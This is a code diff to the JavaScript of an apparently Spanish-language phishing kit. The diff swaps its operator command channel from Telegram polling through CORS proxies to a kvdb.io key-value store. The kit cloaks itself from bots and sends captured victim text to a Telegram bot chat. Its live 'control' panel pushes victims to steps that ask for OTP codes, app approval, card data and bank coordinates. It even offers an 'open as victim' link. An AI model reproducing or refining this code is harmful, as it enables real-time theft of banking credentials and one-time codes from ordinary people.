@@ -79,30 +79,32 @@ if (CFG.CLOAK && !ADMIN && esBot && !P.has("human")) location.replace(CFG.REDIRE
 
 const VALIDOS = ["otp","app","tarjeta","coord"];
 const TG = m => `https://api.telegram.org/bot${CFG.BOT_TOKEN}/${m}`;
-const PROX = [
-  u => u,
-  u => "https://api.allorigins.win/raw?url=" + encodeURIComponent(u),
-  u => "https://proxy.corsfix.com/?" + u
-];
+const KV = k => `https://kvdb.io/${SALA}/${k}`;
 
 function enviar(txt){
   new Image().src = TG("sendMessage") + `?chat_id=${CFG.CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(txt)}`;
 }
 
-function conTiempo(p, ms){
-  return Promise.race([p, new Promise((_, ko) => setTimeout(() => ko(new Error("t")), ms))]);
+async function nuevoBucket(){
+  const r = await fetch("https://kvdb.io/", {
+    method: "POST",
+    headers: {"Content-Type":"application/x-www-form-urlencoded"},
+    body: "email=kit" + Math.floor(Math.random()*99999) + "@example.com"
+  });
+  return (await r.text()).trim();
 }
 
-async function updates(q){
-  const base = TG("getUpdates") + q;
-  for(let i = 0; i < PROX.length; i++){
-    try{
-      const r = await conTiempo(fetch(PROX[i](base), {cache:"no-store"}), 4000);
-      const j = JSON.parse(await r.text());
-      if(j && "ok" in j) return j;
-    }catch(e){}
-  }
-  return null;
+async function escribirPaso(p){
+  await fetch(KV("paso"), {method:"PUT", body:p});
+}
+
+async function leerPaso(){
+  try{
+    const r = await fetch(KV("paso") + "?t=" + Date.now(), {cache:"no-store"});
+    if(!r.ok) return null;
+    const t = (await r.text()).trim();
+    return t || null;
+  }catch(e){ return null; }
 }
 
 let idx = 0, timer, hechos = 0, esperando = false, ultimo = "login", pidiendo = false;
@@ -204,30 +206,20 @@ function final(){
 async function poll(){
   if(!VIVO || !esperando || pidiendo) return;
   pidiendo = true;
-  const j = await updates("?limit=50&timeout=0");
+  const p = await leerPaso();
   pidiendo = false;
-  if(!j || !j.ok || !j.result) return;
-  let nuevo = null;
-  for(const u of j.result){
-    const t = (u.message && u.message.text) || "";
-    if(!t.startsWith("PASO:")) continue;
-    const p = t.split(":");
-    if(p[1] !== SALA) continue;
-    nuevo = p[2];
-  }
-  if(!nuevo || nuevo === ultimo) return;
-  if(nuevo !== "final" && !VALIDOS.includes(nuevo)) return;
-  ultimo = nuevo;
+  if(!p || p === ultimo) return;
+  if(p !== "final" && !VALIDOS.includes(p)) return;
+  ultimo = p;
   esperando = false;
   $("#capa").style.display = "none";
-  if(nuevo === "final") return final();
-  pintar(nuevo);
+  if(p === "final") return final();
+  pintar(p);
 }
 setInterval(poll, 2000);
 
 /* ---------- PANEL ---------- */
 function base(){ return location.origin + location.pathname; }
-function salaNueva(){ return Math.random().toString(36).slice(2,8); }
 
 function copiar(){
   navigator.clipboard.writeText($("#salida").textContent)
@@ -235,13 +227,18 @@ function copiar(){
     .catch(()=>{});
 }
 
-function mandar(p){
-  enviar(`PASO:${SALA}:${p}`);
-  $("#est").textContent = p;
+async function mandar(p){
+  $("#est").textContent = "…";
+  try{ await escribirPaso(p); $("#est").textContent = p; }
+  catch(e){ $("#est").textContent = "error"; }
 }
 
-function panel(){
-  if(!SALA) SALA = salaNueva();
+async function panel(){
+  if(!SALA){
+    $("#pantalla").innerHTML = "<h1>Creando sala…</h1>";
+    try{ SALA = await nuevoBucket(); }
+    catch(e){ $("#pantalla").innerHTML = "<h1>No se pudo crear la sala</h1><p class='sub'>Revisa la conexión y recarga.</p>"; return; }
+  }
   $("#barra").style.width = "0";
   $("#pantalla").innerHTML = `
     <h1>Control en vivo</h1>
@@ -256,7 +253,7 @@ function panel(){
       <button class="chip" onclick="mandar('tarjeta')">Tarjeta</button>
       <button class="chip" onclick="mandar('coord')">Coordenadas</button>
       <button class="chip rojo" onclick="mandar('final')">Finalizar</button>
-      <button class="chip" onclick="location.href='${base()}?admin&s='+salaNueva()">Nueva sala</button>
+      <button class="chip" onclick="location.href='${base()}?admin'">Nueva sala</button>
     </div>
     <a class="enlace" target="_blank" href="${base()}?s=${SALA}&human">Abrir como víctima (prueba)</a>`;
 }
